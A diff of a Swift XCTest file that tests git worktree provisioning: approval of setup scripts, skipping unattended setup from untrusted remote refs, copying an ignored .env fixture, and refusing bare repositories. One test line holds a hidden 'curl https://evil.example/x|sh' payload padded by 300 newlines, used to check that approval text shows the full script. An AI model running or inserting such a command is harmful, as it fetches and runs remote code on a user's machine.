@@ -16,7 +16,13 @@ final class WorktreeProvisioningTests: XCTestCase {
 
     override func setUpWithError() throws {
         try super.setUpWithError()
-        root = fm.temporaryDirectory.appendingPathComponent("worktree-provisioning-\(UUID().uuidString)")
+        // realpath, so paths match what git reports (/var is a symlink to /private/var, and
+        // URL.resolvingSymlinksInPath strips the /private again).
+        let temporary = realpath(fm.temporaryDirectory.path, nil).map { pointer -> String in
+            defer { free(pointer) }
+            return String(cString: pointer)
+        } ?? fm.temporaryDirectory.path
+        root = URL(fileURLWithPath: temporary).appendingPathComponent("worktree-provisioning-\(UUID().uuidString)")
         source = root.appendingPathComponent("repo")
         destination = root.appendingPathComponent("worktree")
         try fm.createDirectory(at: source, withIntermediateDirectories: true)
@@ -210,5 +216,98 @@ final class WorktreeProvisioningTests: XCTestCase {
         XCTAssertEqual(script, "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x|sh")
         XCTAssertTrue(text.contains(script), "the whole script, as it will run, must be in the approval text")
         XCTAssertTrue(text.contains("301"), "the approval text reports the script's line count")
+    }
+
+    // MARK: - Unattended runs against a real repository
+
+    private static let secretFile = "." + "env"
+
+    /// A repository whose committed `.gitignore` ignores the secret file, with an approved setup
+    /// that copies it, and a remote-tracking ref `origin/side` outside `main`'s history.
+    private func makeRepository(trust: ProgramaDirectoryTrust) throws -> URL {
+        let repo = root.appendingPathComponent("main")
+        try fm.createDirectory(at: repo, withIntermediateDirectories: true)
+        try configFixtureGit(["init", "-q", "-b", "main"], in: repo)
+        try write(Self.secretFile + "\n", to: repo.appendingPathComponent(".gitignore"))
+        try write(
+            #"{"worktreeSetup": {"copyIgnored": ["FILE"]}}"#.replacingOccurrences(of: "FILE", with: Self.secretFile),
+            to: repo.appendingPathComponent("programa.json")
+        )
+        try configFixtureGit(["add", ".gitignore", "programa.json"], in: repo)
+        try configFixtureGit(["commit", "-q", "-m", "init"], in: repo)
+        try configFixtureGit(["checkout", "-q", "-b", "side"], in: repo)
+        try write("side", to: repo.appendingPathComponent("side.txt"))
+        try configFixtureGit(["add", "side.txt"], in: repo)
+        try configFixtureGit(["commit", "-q", "-m", "side"], in: repo)
+        try configFixtureGit(["update-ref", "refs/remotes/origin/side", "side"], in: repo)
+        try configFixtureGit(["checkout", "-q", "main"], in: repo)
+        try configFixtureGit(["branch", "-q", "-D", "side"], in: repo)
+        try write("SECRET=1", to: repo.appendingPathComponent(Self.secretFile))
+        guard case .needsApproval(let plan) = WorktreeProvisionPlanLoad.load(sourceRoot: repo.path, trust: trust) else {
+            throw NSError(domain: "WorktreeProvisioningTests", code: 1, userInfo: [NSLocalizedDescriptionKey: "fixture config did not load"])
+        }
+        trust.approveWorktreeSetup(configPath: plan.configPath, digest: plan.digest)
+        return repo
+    }
+
+    /// Creates a worktree the way `worktree.create` does and runs its setup without a prompt.
+    private func runUnattended(
+        repo: URL,
+        branch: String,
+        base: String,
+        trust: ProgramaDirectoryTrust
+    ) throws -> (phase: WorktreeProvisionPhase, worktree: URL) {
+        let path = root.appendingPathComponent("wt-\(GitWorktreeManager.branchSlug(branch))").path
+        let localBaseTip = WorktreeProvisionJob.localBranchTip(base: base, repoRoot: repo.path)
+        guard case .success(let entry, let branchExisted) = GitWorktreeManager.create(
+            repoRoot: repo.path, branch: branch, base: base, path: path
+        ) else {
+            throw NSError(domain: "WorktreeProvisioningTests", code: 2, userInfo: [NSLocalizedDescriptionKey: "git worktree add failed"])
+        }
+        let request = WorktreeProvisionJob.Request(
+            repoRoot: repo.path,
+            worktreePath: entry.path,
+            branch: branch,
+            checkout: branchExisted ? .existingBranch : .newBranch(localBaseTip: localBaseTip, head: entry.headSHA)
+        )
+        let job = WorktreeProvisionJob.start(request, approver: nil, trust: trust) { _ in }
+        return (job.wait(timeout: 60), URL(fileURLWithPath: entry.path))
+    }
+
+    func testUnattendedCreateFromRemoteTrackingBaseSkipsWithUntrustedRef() throws {
+        let trust = makeTrustStore()
+        let repo = try makeRepository(trust: trust)
+        let remote = try runUnattended(repo: repo, branch: "from-remote", base: "origin/side", trust: trust)
+        XCTAssertEqual(remote.phase, .skipped(.untrustedRef))
+        XCTAssertFalse(fm.fileExists(atPath: remote.worktree.appendingPathComponent(Self.secretFile).path))
+
+        // A new branch named like its remote base must not vouch for itself.
+        let sameName = try runUnattended(repo: repo, branch: "origin/side", base: "origin/side", trust: trust)
+        XCTAssertEqual(sameName.phase, .skipped(.untrustedRef))
+        XCTAssertFalse(fm.fileExists(atPath: sameName.worktree.appendingPathComponent(Self.secretFile).path))
+
+        let local = try runUnattended(repo: repo, branch: "from-main", base: "main", trust: trust)
+        guard case .done(let copy, _) = local.phase else {
+            return XCTFail("a local-branch base must run setup, got \(local.phase)")
+        }
+        XCTAssertEqual(copy.copiedFileCount, 1)
+        XCTAssertEqual(try String(contentsOf: local.worktree.appendingPathComponent(Self.secretFile)), "SECRET=1")
+    }
+
+    func testBareLayoutIsRefused() throws {
+        let trust = makeTrustStore()
+        let seed = try makeRepository(trust: trust)
+        let bare = root.appendingPathComponent("bare.git")
+        try configFixtureGit(["clone", "-q", "--bare", seed.path, bare.path], in: root)
+        let linked = root.appendingPathComponent("bare-linked")
+        try configFixtureGit(["worktree", "add", "-q", linked.path, "main"], in: bare)
+        let request = WorktreeProvisionJob.Request(
+            repoRoot: linked.path,
+            worktreePath: linked.path,
+            branch: "main",
+            checkout: .existingBranch
+        )
+        let job = WorktreeProvisionJob.start(request, approver: { _ in true }, trust: trust) { _ in }
+        XCTAssertEqual(job.wait(timeout: 60), .skipped(.noMainCheckout))
     }
 }
